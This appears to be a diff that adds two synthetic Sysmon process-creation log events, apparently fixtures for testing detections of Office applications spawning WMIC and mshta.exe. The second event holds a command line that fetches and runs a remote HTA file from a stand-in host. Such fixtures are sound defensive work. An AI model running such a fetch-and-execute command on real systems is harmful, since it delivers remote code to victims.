@@ -1,0 +1,2 @@
+{"EventID":1,"Computer":"WIN01","ParentImage":"C:\\Program Files\\Microsoft Office\\root\\Office16\\POWERPNT.EXE","Image":"C:\\Windows\\System32\\wbem\\WMIC.exe","CommandLine":"wmic process call create calc.exe","User":"CORP\\alice","@timestamp":"2026-12-18T00:00:00Z"}
+{"EventID":1,"Computer":"WIN01","ParentImage":"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE","Image":"C:\\Windows\\System32\\mshta.exe","CommandLine":"mshta.exe http://example.test/a.hta","User":"CORP\\alice","@timestamp":"2026-12-18T00:01:00Z"}
